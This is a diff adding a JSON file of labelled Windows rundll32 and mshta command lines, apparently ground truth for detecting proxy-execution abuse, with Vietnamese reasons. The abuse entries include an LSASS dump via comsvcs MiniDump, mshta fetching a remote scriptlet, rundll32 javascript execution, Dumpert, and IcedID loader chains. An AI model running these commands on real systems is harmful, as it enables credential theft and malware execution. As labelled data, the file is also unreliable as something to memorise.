@@ -1,0 +1,841 @@
+{
+ "EX2-S001": [
+  {
+   "guid": "{D28789B6-7CDF-5FA1-2501-000000008801}",
+   "binary": "rundll32",
+   "label": "abuse",
+   "reason": "comsvcs MiniDump lên tiến trình lsass",
+   "command": "\"C:\\Windows\\System32\\rundll32.exe\" C:\\windows\\System32\\comsvcs.dll MiniDump 868 C:\\Users\\ADMINI~1\\AppData\\Local\\Temp\\lsass-comsvcs.dmp full"
+  }
+ ],
+ "EX2-S002": [
+  {
+   "guid": "{EF490992-5BED-6413-4521-00000000C702}",
+   "binary": "rundll32",
+   "label": "abuse",
+   "reason": "DavSetCookie tới WebDAV, detection CVE-2023-23397",
+   "command": "rundll32.exe  c:\\windows\\system32\\davclnt.dll,DavSetCookie 10.0.1.14 http://10.0.1.14/foo"
+  },
+  {
+   "guid": "{EF490992-5BA0-6413-3B21-00000000C702}",
+   "binary": "rundll32",
+   "label": "abuse",
+   "reason": "DavSetCookie tới WebDAV, detection CVE-2023-23397",
+   "command": "rundll32.exe  c:\\windows\\system32\\davclnt.dll,DavSetCookie 10.0.1.14 http://10.0.1.14/foo"
+  }
+ ],
+ "EX2-S003": [
+  {
+   "guid": "{0F0CAB0C-2B8C-6034-520E-00000000AD01}",
+   "binary": "rundll32",
+   "label": "abuse",
+   "reason": "rundll32 không tham số do beacon Cobalt Strike tạo",
+   "command": "C:\\Windows\\system32\\rundll32.exe"
+  },
+  {
+   "guid": "{0F0CAB0C-2C05-6034-640E-00000000AD01}",
+   "binary": "rundll32",
+   "label": "abuse",
+   "reason": "rundll32 không tham số do beacon Cobalt Strike tạo",
+   "command": "C:\\Windows\\system32\\rundll32.exe"
+  },
+  {
+   "guid": "{0F0CAB0C-2C06-6034-650E-00000000AD01}",
+   "binary": "rundll32",
+   "label": "abuse",
+   "reason": "rundll32 không tham số do beacon Cobalt Strike tạo",
+   "command": "C:\\Windows\\system32\\rundll32.exe"
+  },
+  {
+   "guid": "{0F0CAB0C-2C43-6034-6D0E-00000000AD01}",
+   "binary": "rundll32",
+   "label": "abuse",
+   "reason": "rundll32 không tham số do beacon Cobalt Strike tạo",
+   "command": "C:\\Windows\\system32\\rundll32.exe"
+  },
+  {
+   "guid": "{64AF4F22-4B6B-6035-710A-00000000AD01}",
+   "binary": "rundll32",
+   "label": "abuse",
+   "reason": "rundll32 không tham số do beacon Cobalt Strike tạo",
+   "command": "C:\\Windows\\System32\\rundll32.exe"
+  },
+  {
+   "guid": "{64AF4F22-4CB6-6035-A30A-00000000AD01}",
+   "binary": "rundll32",
+   "label": "abuse",
+   "reason": "rundll32 không tham số do beacon Cobalt Strike tạo",
+   "command": "C:\\Windows\\System32\\rundll32.exe"
+  },
+  {
+   "guid": "{64AF4F22-4D2A-6035-BF0A-00000000AD01}",
+   "binary": "rundll32",
+   "label": "abuse",
+   "reason": "rundll32 không tham số do beacon Cobalt Strike tạo",
+   "command": "C:\\Windows\\System32\\rundll32.exe"
+  },
+  {
+   "guid": "{64AF4F22-4DEE-6035-E90A-00000000AD01}",
+   "binary": "rundll32",
+   "label": "abuse",
+   "reason": "rundll32 không tham số do beacon Cobalt Strike tạo",
+   "command": "C:\\Windows\\System32\\rundll32.exe"
+  },
+  {
+   "guid": "{21761711-ED4E-607D-A912-00000000BB01}",
+   "binary": "rundll32",
+   "label": "benign",
+   "reason": "Internet Explorer xóa lịch sử",
+   "command": "C:\\Windows\\system32\\rundll32.exe C:\\Windows\\system32\\inetcpl.cpl,ClearMyTracksByProcess Flags:276824072 WinX:0 WinY:0 IEFrame:0000000000000000"
+  },
+  {
+   "guid": "{21761711-ED4E-607D-A812-00000000BB01}",
+   "binary": "rundll32",
+   "label": "benign",
+   "reason": "Internet Explorer xóa lịch sử",
+   "command": "C:\\Windows\\system32\\rundll32.exe C:\\Windows\\system32\\inetcpl.cpl,ClearMyTracksByProcess Flags:276824072 WinX:0 WinY:0 IEFrame:0000000000000000"
+  },
+  {
+   "guid": "{21761711-ED4E-607D-A712-00000000BB01}",
+   "binary": "rundll32",
+   "label": "benign",
+   "reason": "Internet Explorer xóa lịch sử",
+   "command": "C:\\Windows\\system32\\rundll32.exe C:\\Windows\\system32\\inetcpl.cpl,ClearMyTracksByProcess Flags:8388616 WinX:0 WinY:0 IEFrame:0000000000000000"
+  },
+  {
+   "guid": "{21761711-ED8A-607D-B212-00000000BB01}",
+   "binary": "rundll32",
+   "label": "abuse",
+   "reason": "rundll32 không tham số do beacon Cobalt Strike tạo",
+   "command": "C:\\Windows\\SysWOW64\\rundll32.exe"
+  }
+ ],
+ "EX2-S004": [
+  {
+   "guid": "{5EBD8912-BFB8-6156-9700-000000000002}",
+   "binary": "rundll32",
+   "label": "benign",
+   "reason": "COM server của Windows, cha là svchost DcomLaunch",
+   "command": "C:\\Windows\\System32\\rundll32.exe C:\\Windows\\System32\\shell32.dll,SHCreateLocalServerRunDll {9aa46009-3ce0-458a-a354-715610a075e6} -Embedding"
+  }
+ ],
+ "EX2-S006": [
+  {
+   "guid": "{6EDEAD03-0CA2-615C-6E06-00000000FB01}",
+   "binary": "rundll32",
+   "label": "abuse",
+   "reason": "ShimFlushCache, detection xóa shimcache",
+   "command": "Rundll32.exe  apphelp.dll,ShimFlushCache"
+  }
+ ],
+ "EX2-S007": [
+  {
+   "guid": "{4DF467A6-FD81-6138-3FD4-00000000F001}",
+   "binary": "rundll32",
+   "label": "abuse",
+   "reason": "Control_RunDLL nạp CPL của Atomic T1218.002 và docusign.cpl trong Temp",
+   "command": "\"C:\\Windows\\SysWOW64\\rundll32.exe\" \"C:\\Windows\\SysWOW64\\shell32.dll\",#44 C:\\AtomicRedTeam\\atomics\\T1218.002\\bin\\calc.cpl"
+  },
+  {
+   "guid": "{4DF467A6-FD81-6138-3ED4-00000000F001}",
+   "binary": "rundll32",
+   "label": "abuse",
+   "reason": "Control_RunDLL nạp CPL của Atomic T1218.002 và docusign.cpl trong Temp",
+   "command": "\"C:\\Windows\\system32\\rundll32.exe\" Shell32.dll,Control_RunDLL C:\\AtomicRedTeam\\atomics\\T1218.002\\bin\\calc.cpl"
+  },
+  {
+   "guid": "{4DF467A6-FDD4-6138-52D4-00000000F001}",
+   "binary": "rundll32",
+   "label": "abuse",
+   "reason": "Control_RunDLL nạp CPL của Atomic T1218.002 và docusign.cpl trong Temp",
+   "command": "\"C:\\Windows\\SysWOW64\\rundll32.exe\" \"C:\\Windows\\SysWOW64\\shell32.dll\",#44 c:\\users\\administrator\\appdata\\local\\temp\\docusign.cpl"
+  },
+  {
+   "guid": "{4DF467A6-FDD4-6138-51D4-00000000F001}",
+   "binary": "rundll32",
+   "label": "abuse",
+   "reason": "Control_RunDLL nạp CPL của Atomic T1218.002 và docusign.cpl trong Temp",
+   "command": "\"C:\\Windows\\system32\\rundll32.exe\" Shell32.dll,Control_RunDLL c:\\users\\administrator\\appdata\\local\\temp\\docusign.cpl"
+  }
+ ],
+ "EX2-S008": [
+  {
+   "guid": "{3BF36828-EB54-60DD-6302-00000000C801}",
+   "binary": "rundll32",
+   "label": "abuse",
+   "reason": "spoolsv sinh rundll32, khai thác PrintNightmare",
+   "command": "rundll32.exe"
+  },
+  {
+   "guid": "{3BF36828-EB5F-60DD-6C02-00000000C801}",
+   "binary": "rundll32",
+   "label": "abuse",
+   "reason": "spoolsv sinh rundll32, khai thác PrintNightmare",
+   "command": "rundll32.exe"
+  }
+ ],
+ "EX2-S009": [
+  {
+   "guid": "{21761711-D5A2-6081-2A8A-00000000BB01}",
+   "binary": "rundll32",
+   "label": "abuse",
+   "reason": "rundll32 không tham số từ phiên PowerShell từ xa, sinh 7z nén dữ liệu",
+   "command": "C:\\Windows\\syswow64\\rundll32.exe"
+  }
+ ],
+ "EX2-S010": [
+  {
+   "guid": "{21761711-A79A-6081-8384-00000000BB01}",
+   "binary": "rundll32",
+   "label": "abuse",
+   "reason": "Excel gọi DLL IcedID",
+   "command": "rundll32 ..\\oepddl.igk2,DllRegisterServer"
+  },
+  {
+   "guid": "{21761711-A79A-6081-8284-00000000BB01}",
+   "binary": "rundll32",
+   "label": "abuse",
+   "reason": "Excel gọi DLL IcedID",
+   "command": "rundll32 ..\\oepddl.igk1,DllRegisterServer"
+  }
+ ],
+ "EX2-S011": [
+  {
+   "guid": "{2EF863A9-9BFC-63CF-0F01-00000000B202}",
+   "binary": "rundll32",
+   "label": "benign",
+   "reason": "ie4uinit di trú cache",
+   "command": "C:\\Windows\\system32\\RunDll32.exe C:\\Windows\\system32\\migration\\WininetPlugin.dll,MigrateCacheForUser /m /0"
+  },
+  {
+   "guid": "{2EF863A9-9BFC-63CF-0E01-00000000B202}",
+   "binary": "rundll32",
+   "label": "benign",
+   "reason": "ie4uinit di trú cache",
+   "command": "C:\\Windows\\system32\\RunDll32.exe C:\\Windows\\system32\\migration\\WininetPlugin.dll,MigrateCacheForUser /m /0"
+  },
+  {
+   "guid": "{2EF863A9-9BFD-63CF-1501-00000000B202}",
+   "binary": "rundll32",
+   "label": "benign",
+   "reason": "cấu hình IE khi đăng nhập",
+   "command": "\"C:\\Windows\\System32\\rundll32.exe\" \"C:\\Windows\\System32\\iesetup.dll\",IEHardenUser"
+  },
+  {
+   "guid": "{2EF863A9-9BFD-63CF-1401-00000000B202}",
+   "binary": "rundll32",
+   "label": "benign",
+   "reason": "cấu hình IE khi đăng nhập",
+   "command": "\"C:\\Windows\\System32\\rundll32.exe\" \"C:\\Windows\\System32\\iesetup.dll\",IEHardenAdmin"
+  },
+  {
+   "guid": "{2EF863A9-9BFD-63CF-1301-00000000B202}",
+   "binary": "rundll32",
+   "label": "benign",
+   "reason": "dịch vụ AppX",
+   "command": "rundll32.exe AppXDeploymentExtensions.OneCore.dll,ShellRefresh"
+  },
+  {
+   "guid": "{2EF863A9-9C12-63CF-3101-00000000B202}",
+   "binary": "rundll32",
+   "label": "benign",
+   "reason": "COM server của Windows, cha là svchost DcomLaunch",
+   "command": "C:\\Windows\\System32\\rundll32.exe C:\\Windows\\System32\\shell32.dll,SHCreateLocalServerRunDll {9aa46009-3ce0-458a-a354-715610a075e6} -Embedding"
+  },
+  {
+   "guid": "{2EF863A9-9D17-63CF-A501-00000000B202}",
+   "binary": "rundll32",
+   "label": "benign",
+   "reason": "custom action của bộ cài MSI",
+   "command": "rundll32.exe \"C:\\Windows\\Installer\\MSI6D57.tmp\",zzzzInvokeManagedCustomActionOutOfProc SfxCA_1011156 1821 SetupConfigCustomAction!Squirrel.SetupConfigCustomActi"
+  },
+  {
+   "guid": "{2EF863A9-9D1A-63CF-A701-00000000B202}",
+   "binary": "rundll32",
+   "label": "benign",
+   "reason": "custom action của bộ cài MSI",
+   "command": "rundll32.exe \"C:\\Windows\\Installer\\MSI7690.tmp\",zzzzInvokeManagedCustomActionOutOfProc SfxCA_1013468 1827 SetupConfigCustomAction!Squirrel.SetupConfigCustomActi"
+  },
+  {
+   "guid": "{2EF863A9-9EF2-63CF-F801-00000000B202}",
+   "binary": "mshta",
+   "label": "abuse",
+   "reason": "OneNote mở HTA lừa đảo",
+   "command": "\"C:\\Windows\\SysWOW64\\mshta.exe\" \"C:\\Users\\Administrator\\AppData\\Local\\Temp\\2\\OneNote\\16.0\\Exported\\{617CFD0B-A01A-411A-BD9B-4935CD0B24E6}\\NT\\0\\temp‮eno.hta\" {1E"
+  }
+ ],
+ "EX2-S012": [
+  {
+   "guid": "{05ed74c3-0886-6981-4f90-000000005302}",
+   "binary": "rundll32",
+   "label": "abuse",
+   "reason": "log.dll,LogInit, chiến dịch Lotus Blossom",
+   "command": "rundll32.exe  log.dll,LogInit"
+  },
+  {
+   "guid": "{05ed74c3-0591-6981-c08f-000000005302}",
+   "binary": "rundll32",
+   "label": "abuse",
+   "reason": "log.dll,LogInit, chiến dịch Lotus Blossom",
+   "command": "rundll32.exe  log.dll,LogInit"
+  }
+ ],
+ "EX2-S013": [
+  {
+   "guid": "{82A15F94-5A53-6112-4908-00000000E501}",
+   "binary": "rundll32",
+   "label": "benign",
+   "reason": "COM server của Windows, cha là svchost DcomLaunch",
+   "command": "C:\\Windows\\System32\\rundll32.exe C:\\Windows\\System32\\shell32.dll,SHCreateLocalServerRunDll {9aa46009-3ce0-458a-a354-715610a075e6} -Embedding"
+  },
+  {
+   "guid": "{82A15F94-5C43-6112-8408-00000000E501}",
+   "binary": "rundll32",
+   "label": "benign",
+   "reason": "COM server của Windows, cha là svchost DcomLaunch",
+   "command": "C:\\Windows\\System32\\rundll32.exe shell32.dll,SHCreateLocalServerRunDll {24AC8F2B-4D4A-4C17-9607-6A4B14068F97} -Embedding"
+  },
+  {
+   "guid": "{82A15F94-5ED7-6112-DC08-00000000E501}",
+   "binary": "rundll32",
+   "label": "abuse",
+   "reason": "LockWorkStation từ script Conti",
+   "command": "RunDll32.exe  user32.dll,LockWorkStation"
+  }
+ ],
+ "EX2-S014": [
+  {
+   "guid": "{2E2BE06D-786E-60FE-257C-00000000E601}",
+   "binary": "rundll32",
+   "label": "benign",
+   "reason": "custom action của bộ cài MSI",
+   "command": "rundll32.exe \"C:\\Windows\\Installer\\MSI7389.tmp\",zzzzInvokeManagedCustomActionOutOfProc SfxCA_264861140 3093 SetupConfigCustomAction!Squirrel.SetupConfigCustomAc"
+  },
+  {
+   "guid": "{2E2BE06D-7872-60FE-2A7C-00000000E601}",
+   "binary": "rundll32",
+   "label": "benign",
+   "reason": "custom action của bộ cài MSI",
+   "command": "rundll32.exe \"C:\\Windows\\Installer\\MSI8368.tmp\",zzzzInvokeManagedCustomActionOutOfProc SfxCA_264865000 3099 SetupConfigCustomAction!Squirrel.SetupConfigCustomAc"
+  },
+  {
+   "guid": "{2E2BE06D-78B1-60FE-C07D-00000000E601}",
+   "binary": "rundll32",
+   "label": "benign",
+   "reason": "COM server của Windows, cha là svchost DcomLaunch",
+   "command": "C:\\Windows\\System32\\rundll32.exe shell32.dll,SHCreateLocalServerRunDll {24AC8F2B-4D4A-4C17-9607-6A4B14068F97} -Embedding"
+  },
+  {
+   "guid": "{2E2BE06D-78DE-60FE-317E-00000000E601}",
+   "binary": "rundll32",
+   "label": "benign",
+   "reason": "Internet Explorer xóa lịch sử",
+   "command": "C:\\Windows\\system32\\rundll32.exe C:\\Windows\\system32\\inetcpl.cpl,ClearMyTracksByProcess Flags:276824072 WinX:0 WinY:0 IEFrame:0000000000000000"
+  },
+  {
+   "guid": "{2E2BE06D-78DE-60FE-307E-00000000E601}",
+   "binary": "rundll32",
+   "label": "benign",
+   "reason": "Internet Explorer xóa lịch sử",
+   "command": "C:\\Windows\\system32\\rundll32.exe C:\\Windows\\system32\\inetcpl.cpl,ClearMyTracksByProcess Flags:276824072 WinX:0 WinY:0 IEFrame:0000000000000000"
+  },
+  {
+   "guid": "{2E2BE06D-78DE-60FE-2F7E-00000000E601}",
+   "binary": "rundll32",
+   "label": "benign",
+   "reason": "Internet Explorer xóa lịch sử",
+   "command": "C:\\Windows\\system32\\rundll32.exe C:\\Windows\\system32\\inetcpl.cpl,ClearMyTracksByProcess Flags:8388616 WinX:0 WinY:0 IEFrame:0000000000000000"
+  },
+  {
+   "guid": "{2E2BE06D-78EE-60FE-347E-00000000E601}",
+   "binary": "rundll32",
+   "label": "benign",
+   "reason": "Internet Explorer xóa lịch sử",
+   "command": "C:\\Windows\\system32\\rundll32.exe C:\\Windows\\system32\\inetcpl.cpl,ClearMyTracksByProcess Flags:276824072 WinX:0 WinY:0 IEFrame:0000000000000000"
+  },
+  {
+   "guid": "{2E2BE06D-78EE-60FE-337E-00000000E601}",
+   "binary": "rundll32",
+   "label": "benign",
+   "reason": "Internet Explorer xóa lịch sử",
+   "command": "C:\\Windows\\system32\\rundll32.exe C:\\Windows\\system32\\inetcpl.cpl,ClearMyTracksByProcess Flags:276824072 WinX:0 WinY:0 IEFrame:0000000000000000"
+  },
+  {
+   "guid": "{2E2BE06D-78EE-60FE-327E-00000000E601}",
+   "binary": "rundll32",
+   "label": "benign",
+   "reason": "Internet Explorer xóa lịch sử",
+   "command": "C:\\Windows\\system32\\rundll32.exe C:\\Windows\\system32\\inetcpl.cpl,ClearMyTracksByProcess Flags:8388616 WinX:0 WinY:0 IEFrame:0000000000000000"
+  },
+  {
+   "guid": "{2E2BE06D-7918-60FE-407E-00000000E601}",
+   "binary": "rundll32",
+   "label": "benign",
+   "reason": "Internet Explorer xóa lịch sử",
+   "command": "C:\\Windows\\system32\\rundll32.exe C:\\Windows\\system32\\inetcpl.cpl,ClearMyTracksByProcess Flags:276824072 WinX:0 WinY:0 IEFrame:0000000000000000"
+  },
+  {
+   "guid": "{2E2BE06D-7918-60FE-3F7E-00000000E601}",
+   "binary": "rundll32",
+   "label": "benign",
+   "reason": "Internet Explorer xóa lịch sử",
+   "command": "C:\\Windows\\system32\\rundll32.exe C:\\Windows\\system32\\inetcpl.cpl,ClearMyTracksByProcess Flags:276824072 WinX:0 WinY:0 IEFrame:0000000000000000"
+  },
+  {
+   "guid": "{2E2BE06D-7918-60FE-3E7E-00000000E601}",
+   "binary": "rundll32",
+   "label": "benign",
+   "reason": "Internet Explorer xóa lịch sử",
+   "command": "C:\\Windows\\system32\\rundll32.exe C:\\Windows\\system32\\inetcpl.cpl,ClearMyTracksByProcess Flags:8388616 WinX:0 WinY:0 IEFrame:0000000000000000"
+  },
+  {
+   "guid": "{2E2BE06D-79C7-60FE-5A7E-00000000E601}",
+   "binary": "mshta",
+   "label": "abuse",
+   "reason": "chuỗi lây nhiễm IcedID",
+   "command": "\"C:\\Windows\\SysWOW64\\mshta.exe\" \"C:\\Temp\\iceid\\collectionBoxConst.hta\" {1E460BD7-F1C3-4B2E-88BF-4E770A288AF5}{1E460BD7-F1C3-4B2E-88BF-4E770A288AF5} "
+  },
+  {
+   "guid": "{2E2BE06D-79C8-60FE-5B7E-00000000E601}",
+   "binary": "rundll32",
+   "label": "abuse",
+   "reason": "chuỗi lây nhiễm IcedID",
+   "command": "\"C:\\Windows\\System32\\rundll32.exe\" c:\\users\\public\\collectionBoxConst.jpg,PluginInit"
+  },
+  {
+   "guid": "{2E2BE06D-7A27-60FE-837E-00000000E601}",
+   "binary": "rundll32",
+   "label": "benign",
+   "reason": "Internet Explorer xóa lịch sử",
+   "command": "C:\\Windows\\system32\\rundll32.exe C:\\Windows\\system32\\inetcpl.cpl,ClearMyTracksByProcess Flags:276824072 WinX:0 WinY:0 IEFrame:0000000000000000"
+  },
+  {
+   "guid": "{2E2BE06D-7A27-60FE-827E-00000000E601}",
+   "binary": "rundll32",
+   "label": "benign",
+   "reason": "Internet Explorer xóa lịch sử",
+   "command": "C:\\Windows\\system32\\rundll32.exe C:\\Windows\\system32\\inetcpl.cpl,ClearMyTracksByProcess Flags:276824072 WinX:0 WinY:0 IEFrame:0000000000000000"
+  },
+  {
+   "guid": "{2E2BE06D-7A27-60FE-817E-00000000E601}",
+   "binary": "rundll32",
+   "label": "benign",
+   "reason": "Internet Explorer xóa lịch sử",
+   "command": "C:\\Windows\\system32\\rundll32.exe C:\\Windows\\system32\\inetcpl.cpl,ClearMyTracksByProcess Flags:8388616 WinX:0 WinY:0 IEFrame:0000000000000000"
+  },
+  {
+   "guid": "{2E2BE06D-7A69-60FE-937E-00000000E601}",
+   "binary": "mshta",
+   "label": "abuse",
+   "reason": "chuỗi lây nhiễm IcedID",
+   "command": "\"C:\\Windows\\SysWOW64\\mshta.exe\" \"C:\\Temp\\collectionBoxConst.hta\" {1E460BD7-F1C3-4B2E-88BF-4E770A288AF5}{1E460BD7-F1C3-4B2E-88BF-4E770A288AF5} "
+  },
+  {
+   "guid": "{2E2BE06D-7A6A-60FE-957E-00000000E601}",
+   "binary": "rundll32",
+   "label": "abuse",
+   "reason": "chuỗi lây nhiễm IcedID",
+   "command": "\"C:\\Windows\\System32\\rundll32.exe\" c:\\users\\public\\collectionBoxConst.jpg,PluginInit"
+  },
+  {
+   "guid": "{2E2BE06D-7A6A-60FE-947E-00000000E601}",
+   "binary": "rundll32",
+   "label": "abuse",
+   "reason": "chuỗi lây nhiễm IcedID",
+   "command": "\"C:\\Windows\\System32\\rundll32.exe\" c:\\users\\public\\collectionBoxConst.jpg,PluginInit"
+  },
+  {
+   "guid": "{2E2BE06D-7D00-60FE-037F-00000000E601}",
+   "binary": "mshta",
+   "label": "abuse",
+   "reason": "chuỗi lây nhiễm IcedID",
+   "command": "\"C:\\Windows\\SysWOW64\\mshta.exe\" \"C:\\Temp\\iceid\\collectionBoxConst.hta\" {1E460BD7-F1C3-4B2E-88BF-4E770A288AF5}{1E460BD7-F1C3-4B2E-88BF-4E770A288AF5} "
+  },
+  {
+   "guid": "{2E2BE06D-7D01-60FE-047F-00000000E601}",
+   "binary": "rundll32",
+   "label": "abuse",
+   "reason": "chuỗi lây nhiễm IcedID",
+   "command": "\"C:\\Windows\\System32\\rundll32.exe\" c:\\users\\public\\collectionBoxConst.jpg,PluginInit"
+  },
+  {
+   "guid": "{2E2BE06D-7D02-60FE-057F-00000000E601}",
+   "binary": "rundll32",
+   "label": "abuse",
+   "reason": "chuỗi lây nhiễm IcedID",
+   "command": "\"C:\\Windows\\System32\\rundll32.exe\" c:\\users\\public\\collectionBoxConst.jpg,PluginInit"
+  },
+  {
+   "guid": "{2E2BE06D-7E4B-60FE-397F-00000000E601}",
+   "binary": "rundll32",
+   "label": "unclear",
+   "reason": "rundll32 không tham số mở trong trình gỡ lỗi của người phân tích",
+   "command": "\"C:\\Windows\\System32\\rundll32.exe\""
+  },
+  {
+   "guid": "{2E2BE06D-7E7A-60FE-417F-00000000E601}",
+   "binary": "rundll32",
+   "label": "abuse",
+   "reason": "chuỗi lây nhiễm IcedID",
+   "command": "\"C:\\Windows\\System32\\rundll32.exe\" \"C:\\Temp\\iceid\\sadl.dll\""
+  },
+  {
+   "guid": "{2E2BE06D-7E89-60FE-427F-00000000E601}",
+   "binary": "rundll32",
+   "label": "abuse",
+   "reason": "chuỗi lây nhiễm IcedID",
+   "command": "\"C:\\Windows\\System32\\rundll32.exe\" \"C:\\Temp\\iceid\\sadl.dll\""
+  },
+  {
+   "guid": "{2E2BE06D-7FED-60FE-777F-00000000E601}",
+   "binary": "rundll32",
+   "label": "abuse",
+   "reason": "chuỗi lây nhiễm IcedID",
+   "command": "\"C:\\Windows\\System32\\rundll32.exe\" \"C:\\Temp\\iceid\\sadl.dll\",update /i:\"ComicFantasy\\license.dat\""
+  },
+  {
+   "guid": "{2E2BE06D-82D8-60FE-CE7F-00000000E601}",
+   "binary": "rundll32",
+   "label": "abuse",
+   "reason": "chuỗi lây nhiễm IcedID",
+   "command": "\"C:\\Windows\\System32\\rundll32.exe\" \"C:\\Temp\\iceid\\sadl.dll\",update /i:\"ComicFantasy\\license.dat\""
+  },
+  {
+   "guid": "{2E2BE06D-87AE-60FE-6480-00000000E601}",
+   "binary": "rundll32",
+   "label": "abuse",
+   "reason": "chuỗi lây nhiễm IcedID",
+   "command": "\"C:\\Windows\\System32\\rundll32.exe\" \"C:\\Temp\\iceid\\sadl.dll\",update /i:\"ComicFantasy\\license.dat\""
+  },
+  {
+   "guid": "{2E2BE06D-897C-60FE-9D80-00000000E601}",
+   "binary": "rundll32",
+   "label": "abuse",
+   "reason": "chuỗi lây nhiễm IcedID",
+   "command": "\"C:\\Windows\\System32\\rundll32.exe\" \"C:\\Temp\\iceid\\sadl.dll\",update /i:\"ComicFantasy\\license.dat\""
+  },
+  {
+   "guid": "{2E2BE06D-8C16-60FE-EC80-00000000E601}",
+   "binary": "rundll32",
+   "label": "abuse",
+   "reason": "chuỗi lây nhiễm IcedID",
+   "command": "\"C:\\Windows\\System32\\rundll32.exe\" \"C:\\Temp\\iceid\\sadl.dll\",update /i:\"ComicFantasy\\license.dat\""
+  },
+  {
+   "guid": "{2E2BE06D-8CDD-60FE-0281-00000000E601}",
+   "binary": "rundll32",
+   "label": "abuse",
+   "reason": "chuỗi lây nhiễm IcedID",
+   "command": "\"C:\\Windows\\System32\\rundll32.exe\" \"C:\\Temp\\iceid\\sadl.dll\",update /i:\"ComicFantasy\\license.dat\""
+  },
+  {
+   "guid": "{2E2BE06D-92FB-60FE-BD81-00000000E601}",
+   "binary": "rundll32",
+   "label": "abuse",
+   "reason": "chuỗi lây nhiễm IcedID",
+   "command": "rundll32  C:\\Users\\administrator\\AppData\\Local\\administrator\\Tetoomdu64.dll\",update /i:\"ComicFantasy\\license.dat"
+  },
+  {
+   "guid": "{2E2BE06D-9312-60FE-C481-00000000E601}",
+   "binary": "rundll32",
+   "label": "abuse",
+   "reason": "chuỗi lây nhiễm IcedID",
+   "command": "rundll32  C:\\Users\\administrator\\AppData\\Local\\administrator\\Tetoomdu64.dll\",update /i:\"ComicFantasy\\license.dat"
+  },
+  {
+   "guid": "{2E2BE06D-932A-60FE-C781-00000000E601}",
+   "binary": "rundll32",
+   "label": "abuse",
+   "reason": "chuỗi lây nhiễm IcedID",
+   "command": "rundll32  \"C:\\Users\\administrator\\AppData\\Local\\administrator\\Tetoomdu64.dll\",update /i:\"ComicFantasy\\license.dat"
+  },
+  {
+   "guid": "{2E2BE06D-9A2B-60FE-A482-00000000E601}",
+   "binary": "mshta",
+   "label": "abuse",
+   "reason": "chuỗi lây nhiễm IcedID",
+   "command": "\"C:\\Windows\\SysWOW64\\mshta.exe\" \"C:\\Temp\\iceid\\collectionBoxConst.hta\" {1E460BD7-F1C3-4B2E-88BF-4E770A288AF5}{1E460BD7-F1C3-4B2E-88BF-4E770A288AF5} "
+  },
+  {
+   "guid": "{2E2BE06D-9A2D-60FE-A682-00000000E601}",
+   "binary": "rundll32",
+   "label": "abuse",
+   "reason": "chuỗi lây nhiễm IcedID",
+   "command": "\"C:\\Windows\\System32\\rundll32.exe\" c:\\users\\public\\collectionBoxConst.jpg,PluginInit"
+  },
+  {
+   "guid": "{2E2BE06D-9A2D-60FE-A582-00000000E601}",
+   "binary": "rundll32",
+   "label": "abuse",
+   "reason": "chuỗi lây nhiễm IcedID",
+   "command": "\"C:\\Windows\\System32\\rundll32.exe\" c:\\users\\public\\collectionBoxConst.jpg,PluginInit"
+  }
+ ],
+ "EX2-S016": [
+  {
+   "guid": "{43EB4363-57AC-60F5-D50A-00000000E501}",
+   "binary": "rundll32",
+   "label": "benign",
+   "reason": "custom action của bộ cài MSI",
+   "command": "rundll32.exe \"C:\\Windows\\Installer\\MSI282F.tmp\",zzzzInvokeManagedCustomActionOutOfProc SfxCA_8203578 26613 SetupConfigCustomAction!Squirrel.SetupConfigCustomAct"
+  },
+  {
+   "guid": "{43EB4363-57B3-60F5-D80A-00000000E501}",
+   "binary": "rundll32",
+   "label": "benign",
+   "reason": "custom action của bộ cài MSI",
+   "command": "rundll32.exe \"C:\\Windows\\Installer\\MSI41E2.tmp\",zzzzInvokeManagedCustomActionOutOfProc SfxCA_8209796 26619 SetupConfigCustomAction!Squirrel.SetupConfigCustomAct"
+  },
+  {
+   "guid": "{43EB4363-5971-60F5-FB0C-00000000E501}",
+   "binary": "mshta",
+   "label": "abuse",
+   "reason": "HTA của TrickBot sinh regsvr32",
+   "command": "\"C:\\Windows\\SysWOW64\\mshta.exe\" \"C:\\programdata\\boxDelInd.hta\" {1E460BD7-F1C3-4B2E-88BF-4E770A288AF5}{1E460BD7-F1C3-4B2E-88BF-4E770A288AF5} "
+  }
+ ],
+ "EX2-E003": [
+  {
+   "guid": "{747f3d96-ddb6-5d31-0000-0010273d4c00}",
+   "binary": "rundll32",
+   "label": "benign",
+   "reason": "COM server của Windows, cha là svchost DcomLaunch",
+   "command": "C:\\Windows\\System32\\rundll32.exe C:\\Windows\\System32\\shell32.dll,SHCreateLocalServerRunDll {9aa46009-3ce0-458a-a354-715610a075e6} -Embedding"
+  }
+ ],
+ "EX2-E005": [
+  {
+   "guid": "{747f3d96-661e-5d3f-0000-00107f248700}",
+   "binary": "mshta",
+   "label": "abuse",
+   "reason": "script thử EDR gọi mshta và rundll32",
+   "command": "mshta.exe  javascript:a=GetObject(\"script:https://raw.githubusercontent.com/op7ic/EDR-Testing-Script/master/Payloads/Mshta_calc.sct\").Exec();close();"
+  },
+  {
+   "guid": "{747f3d96-664d-5d3f-0000-00108d5b8c00}",
+   "binary": "rundll32",
+   "label": "abuse",
+   "reason": "script thử EDR gọi mshta và rundll32",
+   "command": "rundll32  AllTheThings.dll,EntryPoint"
+  },
+  {
+   "guid": "{747f3d96-664d-5d3f-0000-0010bb5d8c00}",
+   "binary": "rundll32",
+   "label": "abuse",
+   "reason": "script thử EDR gọi mshta và rundll32",
+   "command": "rundll32  AllTheThings.dll,EntryPoint"
+  },
+  {
+   "guid": "{747f3d96-6652-5d3f-0000-001058828c00}",
+   "binary": "rundll32",
+   "label": "abuse",
+   "reason": "script thử EDR gọi mshta và rundll32",
+   "command": "rundll32.exe  javascript:\"\\..\\mshtml,RunHTMLApplication \";document.write();GetObject(\"script:https://raw.githubusercontent.com/op7ic/EDR-Testing-Script/master/P"
+  },
+  {
+   "guid": "{747f3d96-6657-5d3f-0000-001011298d00}",
+   "binary": "rundll32",
+   "label": "abuse",
+   "reason": "script thử EDR gọi mshta và rundll32",
+   "command": "rundll32.exe  javascript:\"\\..\\mshtml,RunHTMLApplication \";document.write();h=new0ActiveXObject(\"WScript.Shell\").run(\"calc.exe\",0,true);try{h.Send();b=h.Response"
+  }
+ ],
+ "EX2-E043": [
+  {
+   "guid": "{ecad0485-88d6-5d0c-0000-001007aa1d00}",
+   "binary": "rundll32",
+   "label": "abuse",
+   "reason": "Dumpert, công cụ dump LSASS dạng DLL",
+   "command": "rundll32.exe  .\\Outflank-Dumpert-DLL.dll, Dump"
+  }
+ ],
+ "EX2-E065": [
+  {
+   "guid": "{747f3d96-9f61-5e75-0000-0010686a1e00}",
